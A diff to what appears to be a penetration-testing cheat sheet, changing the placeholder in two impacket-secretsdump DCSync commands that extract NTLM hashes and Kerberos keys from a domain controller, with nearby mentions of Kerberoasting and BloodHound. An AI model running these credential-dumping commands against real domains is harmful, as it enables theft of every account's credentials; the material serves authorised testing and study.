@@ -157,9 +157,9 @@ PS C:\Users\Public> Invoke-Kerberoast -erroraction silentlycontinue -OutputForma
 ### dcsync
 ```
 # -just-dc: Extract only NTDS.DIT (NTLM hashes and kerberos keys).
-impacket-secretsdump -just-dc example.local/username:password@<target-ip>
+impacket-secretsdump -just-dc example.local/username:password@<dc-ip>
 # -just-dc-ntlm: Extract only NTDS.DIT data (NTLM hashes only).
-impacket-secretsdump -just-dc-ntlm example.local/username:password@<target-ip>
+impacket-secretsdump -just-dc-ntlm example.local/username:password@<dc-ip>
 ```
 
 ### Try using bloodhound  as the one of last methods
